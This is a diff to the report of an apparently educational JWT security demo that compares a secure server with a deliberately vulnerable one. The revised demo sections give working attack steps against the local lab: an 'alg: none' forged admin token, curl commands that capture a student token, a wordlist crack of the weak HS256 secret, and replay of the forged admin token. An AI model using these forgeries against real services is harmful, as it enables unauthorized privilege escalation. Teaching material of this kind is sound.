@@ -253,7 +253,7 @@ sequenceDiagram
 | `internal/token/token_test.go` | Secure/vulnerable token tests |
 | `internal/token/algconfusion_test.go` | Algorithm-confusion tests |
 | `forge_confusion.py` | Standard-library Python script that forges the confusion token |
-| `forge_vulnerable.py` | Standard-library Python script that generates the Demo 1 forged tokens |
+| `forge_vulnerable.py` | Standard-library Python script that cracks the weak secret and forges an admin token |
 | `web/` | Browser client for the demo |
 | `demo.md` | Step-by-step live demo walkthrough |
 | `docs/report.md` | This report |
@@ -363,9 +363,11 @@ PEM file, creates an `HS256` header and an arbitrary payload, computes
 
 #### `forge_vulnerable.py`
 
-Generates both Demo 1 tokens: the unsigned `alg: none` token (empty signature)
-and the weak-secret token signed with `HS256` using key `"secret"` and payload
-`{"username":"student","role":"admin","exp":1}`.
+Simulates the weak-secret attack. Given a normal `student` JWT, it tries
+candidate secrets from a small wordlist, recomputes
+`HMAC-SHA256(candidate, header.payload)`, and compares it with the token
+signature. When the secret `"secret"` is recovered, it signs a new admin token
+with payload `{"username":"student","role":"admin","exp":1}`.
 
 ### 3.4 Cryptographic Implementation Summary
 
@@ -396,8 +398,13 @@ vulnerable verifier accepts it.
 const weakSecret = "secret"
 ```
 
-Because the key is fixed and guessable, an attacker can sign any HS256 token
-directly.
+Because the key is fixed and guessable, an attacker can recover it offline from
+any valid HS256 token. For each candidate secret from a wordlist, the attacker
+computes `HMAC-SHA256(candidate, header.payload)` and compares it with the
+token's signature. When the candidate `secret` matches, the attacker signs an
+arbitrary payload — such as `role: admin` — with the recovered key.
+`forge_vulnerable.py` demonstrates this dictionary attack against a normal
+`student` token obtained from `/api/login`.
 
 #### Missing expiration validation
 
@@ -499,42 +506,59 @@ The browser client is available at `http://localhost:<port>/`.
 
 ### 4.3 Demo 1: Vulnerable Mode (`alg: none` and Weak Secret)
 
-Open `http://localhost:8081`, log in as `student` / `demo`. The Demo 1 tokens
-are forged locally by `forge_vulnerable.py` (they do not come from `/api/login`):
+**Attack A — forge an `alg: none` token (no secret needed)**
 
-```fish
-python3 forge_vulnerable.py
-```
-
-- **`alg: none` token**: encode header `{"alg":"none","typ":"JWT"}` and payload
-  `{"username":"student","role":"admin"}` as Base64URL without padding, join
-  them with a dot, and leave the signature empty: `header.payload.`
-- **Weak-secret token**: use header `{"alg":"HS256","typ":"JWT"}` and payload
-  `{"username":"student","role":"admin","exp":1}`, sign
-  `header.payload` with `HMAC-SHA256(key="secret")`, Base64URL-encode the
-  signature, and append it.
-
-Then run this in the browser console:
+Encode header `{"alg":"none","typ":"JWT"}` and payload
+`{"username":"student","role":"admin"}` as Base64URL without padding, join
+them with a dot, and leave the signature empty: `header.payload.`. Run this in
+the browser console at `http://localhost:8081`:
 
 ```js
 token = "eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJ1c2VybmFtZSI6InN0dWRlbnQiLCJyb2xlIjoiYWRtaW4ifQ.";
 document.getElementById("profileBtn").click();
 ```
 
-Expected results:
-
 - **Get profile** → `{"username":"student","role":"admin"}`
 - **Admin panel** → `200 {"message":"admin panel","username":"student"}`
 
 The same forged token on secure mode (`http://localhost:8080`) returns `401`.
 
-Weak-secret token signed with `"secret"` and already expired (`exp: 1`):
+**Attack B — brute-force the weak secret, then forge an admin token**
 
-```text
-eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InN0dWRlbnQiLCJyb2xlIjoiYWRtaW4iLCJleHAiOjF9.nDhjbNCt0CHpxnyfyzuGzxnPKbhXKq9AI7ZB0bb2xFc
+1. Log in as `student` / `demo` and capture the normal HS256 token:
+
+```fish
+set TOKEN (curl -s -XPOST localhost:8081/api/login -H 'Content-Type: application/json' -d '{"username":"student","password":"demo"}' | python3 -c 'import json,sys; print(json.load(sys.stdin)["token"])')
+curl -i localhost:8081/api/admin -H "Authorization: Bearer $TOKEN"
+# 403 forbidden
 ```
 
-Vulnerable mode accepts it (`200`); secure mode rejects it (`401`).
+2. For HS256, `signature = HMAC-SHA256(secret, header + "." + payload)`. The
+   attacker tries candidate secrets from a wordlist offline, recomputes the HMAC
+   over the captured token's `header.payload`, and compares it with the token
+   signature. The candidate `secret` matches, recovering the key.
+
+3. Use the recovered secret to sign a new admin token:
+
+```fish
+python3 forge_vulnerable.py $TOKEN
+# recovered secret: secret
+# forged admin token: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InN0dWRlbnQiLCJyb2xlIjoiYWRtaW4iLCJleHAiOjF9.nDhjbNCt0CHpxnyfyzuGzxnPKbhXKq9AI7ZB0bb2xFc
+```
+
+The forged payload is `{"username":"student","role":"admin","exp":1}`;
+its `exp` is in the past, but vulnerable mode ignores expiration.
+
+4. Replay it:
+
+```fish
+set FORGED (python3 forge_vulnerable.py $TOKEN | sed -n 's/^forged admin token: //p')
+curl -s localhost:8081/api/admin -H "Authorization: Bearer $FORGED"
+# {"message":"admin panel","username":"student"}  -> 200
+```
+
+Vulnerable mode accepts the forged token (`200`); secure mode rejects it
+(`401`).
 
 ### 4.4 Demo 2: Algorithm Confusion (`RS256 → HS256`)
 
